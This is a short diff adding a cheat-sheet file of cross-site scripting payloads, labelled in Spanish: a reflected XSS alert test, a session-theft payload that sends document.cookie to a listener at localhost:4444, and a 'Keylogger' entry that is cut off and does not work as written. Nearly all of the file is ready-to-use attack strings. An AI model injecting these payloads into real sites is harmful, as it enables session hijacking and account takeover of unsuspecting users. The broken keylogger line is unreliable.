@@ -1,0 +1,7 @@
+-- Reflected XSS
+"><script>alert('XSS Reflected')</script>
+-- Stored XSS
+-- Robo de session 
+"><script>fetch('http://localhost:4444?cookie=' + document.cookie);</script>
+-- Keylogger
+"><script>document.</script>
